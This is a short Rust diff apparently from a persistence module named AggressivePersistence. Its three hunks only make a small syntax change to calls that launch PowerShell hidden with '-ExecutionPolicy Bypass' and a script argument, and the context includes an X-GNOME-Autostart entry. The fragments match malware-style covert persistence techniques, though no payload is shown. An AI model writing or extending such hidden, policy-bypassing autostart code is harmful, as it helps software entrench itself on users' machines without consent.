@@ -239,7 +239,7 @@ impl AggressivePersistence {
             );
             
             let _ = hidden_cmd("powershell")
-                .args(&["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
+                .args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
                 .output();
         }
         
@@ -338,7 +338,7 @@ X-GNOME-Autostart-enabled=true
         );
         
         let output = hidden_cmd("powershell")
-            .args(&["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
+            .args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
             .output();
         
         match output {
@@ -526,7 +526,7 @@ X-GNOME-Autostart-enabled=true
             );
             
             let _ = hidden_cmd("powershell")
-                .args(&["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
+                .args(["-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", &ps_script])
                 .output();
         }
         
